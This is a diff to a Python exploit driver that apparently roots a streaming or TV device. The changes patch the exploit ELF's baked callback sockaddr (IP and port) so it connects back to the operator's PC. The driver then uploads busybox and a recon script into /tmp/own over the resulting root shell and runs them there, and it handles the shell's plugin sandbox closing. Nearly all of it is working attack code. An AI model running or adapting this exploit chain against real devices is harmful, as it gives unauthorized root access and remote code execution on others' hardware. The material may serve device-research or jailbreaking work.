@@ -16,6 +16,7 @@ Config (config.json at the repo root, see console UI):
 import json
 import os
 import re
+import shlex
 import socket
 import struct
 import sys
@@ -65,6 +66,7 @@ GO_HOME = bool(DEVICE.get("goHome", True))
 SHOW_CONSOLE = bool(DEVICE.get("showConsole", False))
 CONSOLE_WATCH = bool(DEVICE.get("consoleWatch", True))
 LAUNCH_APP = str(DEVICE.get("launchApp") or "")
+BOOT_APP = str(DEVICE.get("bootApp") or "")  # device boot auto-launch ("" = none)
 HISTORY = os.environ.get("POC_HISTORY", "")
 DEVICE_IP = os.environ.get("DEVICE_IP", "")
 PCIP = ""  # resolved in main(): config override -> route to device -> default route
@@ -96,13 +98,38 @@ def ip_imm16s(ip):
     return lo, hi
 
 
-def patch_mtbl(src, ip):
-    """Patch the exploit ELF's baked callback IP to ip (in memory)."""
+def patch_mtbl(src, ip, port=5566):
+    """Patch the exploit ELF's baked callback sockaddr (IP + port) in memory."""
     import struct
+    parts = [int(x) for x in ip.split(".")]
+    ipw = parts[0] | (parts[1] << 8) | (parts[2] << 16) | (parts[3] << 24)
+    saw = 0x0002 | ((port & 0xFF) << 24) | (((port >> 8) & 0xFF) << 16)
+    blob = bytearray(src)
+    # Current builds keep the sockaddr in a literal pool: (AF_INET, port)
+    # followed by the IP word (baked 5566 / 10.0.0.1).  Match the baked
+    # IP or the requested IP so patching twice is a no-op.
+    i = -1
+    for ipword in (0x0100000A, ipw):
+        j = blob.find(struct.pack("<I", ipword))
+        while j >= 4:
+            if (struct.unpack_from("<I", blob, j - 4)[0] & 0xFFFF) == 0x0002:
+                i = j - 4
+                break
+            j = blob.find(struct.pack("<I", ipword), j + 1)
+        if i >= 0:
+            break
+    if i >= 0:
+        curw = struct.unpack_from("<I", blob, i)[0]
+        cur = struct.unpack_from("<I", blob, i + 4)[0]
+        if (curw, cur) == (saw, ipw):
+            return bytes(blob), False
+        struct.pack_into("<I", blob, i, saw)
+        struct.pack_into("<I", blob, i + 4, ipw)
+        return bytes(blob), True
+    # Older builds materialized the IP with movw/movt at fixed offsets.
     lo, hi = ip_imm16s(ip)
     want_movw = arm_mov(lo, False)
     want_movt = arm_mov(hi, True)
-    blob = bytearray(src)
     cur = struct.unpack_from("<I", blob, MTBL_MOVW_OFF)[0]
     cur2 = struct.unpack_from("<I", blob, MTBL_MOVT_OFF)[0]
     if (cur, cur2) == (want_movw, want_movt):
@@ -112,8 +139,9 @@ def patch_mtbl(src, ip):
             (MTBL_MOVT_OFF, cur2, want_movt, "movt")):
         shape = curw & 0x0FF00000
         if shape not in (0x03000000, 0x03400000):
-            raise SystemExit("[!] mtbl %s at 0x%x does not look like a movw/movt "
-                             "(%08x); refusing to patch" % (kind, off, curw))
+            raise ValueError("mtbl %s at 0x%x does not look like a movw/movt "
+                             "(%08x) and no sockaddr literal was found"
+                             % (kind, off, curw))
     struct.pack_into("<I", blob, MTBL_MOVW_OFF, want_movw)
     struct.pack_into("<I", blob, MTBL_MOVT_OFF, want_movt)
     return bytes(blob), True
@@ -263,15 +291,30 @@ def session(conn, s5, shell, expl, script, extras):
         for local, remote in extras:
             upload(rconn, local, remote, 60.0)
 
+        script_out = b""
         if script:
             upload(rconn, patch_script(open(script, "rb").read(), PCIP),
                    "/tmp/own/recon.sh", 15.0)
-            rconn.sendall(b"/tmp/own/busybox sh /tmp/own/recon.sh 2>&1\n")
-            read_until(rconn, b"=== RECON-DONE", 180.0)
+            rconn.sendall(
+                ("POC_BOOT_APP=%s /tmp/own/busybox sh /tmp/own/recon.sh 2>&1\n"
+                 % shlex.quote(BOOT_APP)).encode())
+            script_out = read_until(rconn, b"=== RECON-DONE", 180.0)
             read_dur(rconn, 0.5)
         else:
             rconn.sendall(b"id; uname -a\n")
             read_dur(rconn, 1.5)
+
+        # The store install closes the chain app (ECP Home), which removes the
+        # root shell's plugin sandbox (/tmp/own, /proc/1/root).  setup.sh keeps
+        # running detached in the real root, so skip the remaining in-sandbox
+        # steps.  If the shell died before its marker, log one so restore.sh
+        # does not wait out its 180 s timeout.
+        if b"=== SANDBOX-GONE" in script_out or (
+                script and b"=== RECON-DONE" not in script_out):
+            if b"=== RECON-DONE" not in script_out:
+                out(b"\n=== RECON-DONE (root shell closed; setup continues detached)\n")
+            out(b"[*] app closed; store setup continues detached in the real root\n")
+            return
 
         if EXT_TERM_ON:
             out(("[*] starting external terminal on :%d\n" % EXT_TERM_PORT).encode())
@@ -364,16 +407,15 @@ def main():
     PCIP = pc_ip()
     if PCIP:
         try:
-            expl_bytes, changed = patch_mtbl(expl_bytes, PCIP)
+            expl_bytes, changed = patch_mtbl(expl_bytes, PCIP, ROOT_PORT)
             if changed:
-                out(("[*] patched %s callback IP -> %s (0x%x/0x%x)\n"
-                     % (os.path.basename(EXPLOIT), PCIP,
-                        MTBL_MOVW_OFF, MTBL_MOVT_OFF)).encode())
+                out(("[*] patched %s callback -> %s:%d\n"
+                     % (os.path.basename(EXPLOIT), PCIP, ROOT_PORT)).encode())
             else:
-                out(("[*] %s callback IP already %s\n"
-                     % (os.path.basename(EXPLOIT), PCIP)).encode())
+                out(("[*] %s callback already %s:%d\n"
+                     % (os.path.basename(EXPLOIT), PCIP, ROOT_PORT)).encode())
         except Exception as e:
-            out(("[!] could not patch %s: %r (uploading as-is)\n"
+            out(("[!] could not patch %s: %s (uploading as-is)\n"
                  % (os.path.basename(EXPLOIT), e)).encode())
     else:
         out(b"[!] PC IP unknown - mtbl callback will use its baked IP\n")
